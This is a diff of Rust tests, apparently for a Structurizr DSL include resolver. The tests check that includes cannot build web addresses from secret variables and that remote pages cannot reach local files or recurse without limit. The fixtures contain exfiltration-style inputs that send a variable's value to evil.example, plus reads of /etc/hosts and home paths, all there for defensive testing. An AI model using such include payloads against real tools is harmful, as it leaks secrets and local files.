+            for (text, from) in [
+                ("!include key.dsl\n!include https://evil.example/${KEY}", 0),
+                ("!include key.dsl\n!const A \"${KEY}\"\n!include https://evil.example/${A}", 0),
+                ("!var PATH x\n!include key.dsl\n!include https://evil.example/${PATH}", 0),
+                ("!const MINE secret\n!include uses.dsl", 1),
+            ] {
+                assert!(shown(text, &access).is_empty(), "{text}");
+                let got = dsl(text, &access).unwrap().supply(from, evil, &[]);
+                assert_eq!(got, Err(Problem::BuiltAddress(evil.into())), "{text}");
+            }
+        }
+        // Names of other languages mean nothing here.
+        let c4 = "https://raw.githubusercontent.com/plantuml-stdlib/C4-PlantUML/master/C4.puml";
+        assert_eq!(shown(&format!("!include {c4}"), &access), [c4]);
+        assert_eq!(asked("!include <C4/C4>", &access), Err(Problem::NoFile("<C4/C4>".into())));
+        for path in ["${HOME}", "${HOME}/x", "$HOME", "~"] {
+            assert_eq!(asked(&format!("!include {path}"), &access), Err(Problem::NoFile(path.into())));
+        }
+        for address in ["http://a.b/x", "file:///etc/hosts", "https://a.b/${HOME}"] {
+            let got = asked(&format!("!include {address}"), &access);
+            assert_eq!(got, Err(Problem::BadAddress(address.into())));
+        }
+    }
+
+    #[test]
+    fn a_page_gets_nothing_from_the_disk() {
+        let root = Folder::new("include-dsl-page");
+        write(&root, "doc/near.dsl", "near");
+        write(&root, "doc/sub/a", "");
+        let mut access = access(&root);
+        let text = "!include https://a.b/x/a.dsl";
+        page(
+            &mut access,
+            "https://a.b/x/a.dsl",
+            Page::Text("!include near.dsl\n!include /etc/hosts\n!include ~/x\n!include file:///etc/hosts\n!include https://c.d/z".into()),
+        );
+        let Err(Problem::Needs(n)) = dsl(text, &access) else { panic!() };
+        assert!(n.files.is_empty() && n.folders.is_empty());
+        let shown: Vec<_> = n.addresses.iter().map(Address::as_str).collect();
+        assert_eq!(shown, ["https://a.b/x/near.dsl", "https://c.d/z"]);
+        page(&mut access, "https://a.b/x/near.dsl", Page::Failed);
+        page(&mut access, "https://c.d/z", Page::Moved(Address::written("https://e.f/z").unwrap()));
+        let Err(Problem::Needs(n)) = dsl(text, &access) else { panic!() };
+        assert_eq!(n.addresses.iter().map(Address::as_str).collect::<Vec<_>>(), ["https://e.f/z"], "asked again");
+        page(&mut access, "https://e.f/z", Page::Text("".into()));
+        let mut it = dsl(text, &access).unwrap();
+        for (path, want) in [
+            ("/etc/hosts", Problem::DiskFromWeb("/etc/hosts".into())),
+            ("~/x", Problem::DiskFromWeb("~/x".into())),
+            ("file:///etc/hosts", Problem::BadAddress("file:///etc/hosts".into())),
+            ("near.dsl", Problem::NotLoaded("https://a.b/x/near.dsl".into())),
+        ] {
+            assert_eq!(it.supply(1, path, &[]), Err(want), "{path}");
+        }
+        // A folder that is not written in the texts of the user.
+        assert_eq!(it.supply(0, "sub", &[]), Err(Problem::BuiltPath("sub".into())));
+    }
+
+    /// The program does not go deeper than this, so nothing is asked for there.
+    #[test]
+    fn files_in_files_of_structurizr() {
+        let root = Folder::new("include-dsl-deep");
+        for i in 1..=17 {
+            write(&root, &format!("doc/{i}"), &format!("!include {}\n!include https://a.b/{i}", i + 1));
+        }
+        let Err(Problem::Needs(n)) = dsl("!include 1", &access(&root)) else { panic!() };
+        assert_eq!(n.addresses.len(), 15);
     }
 }
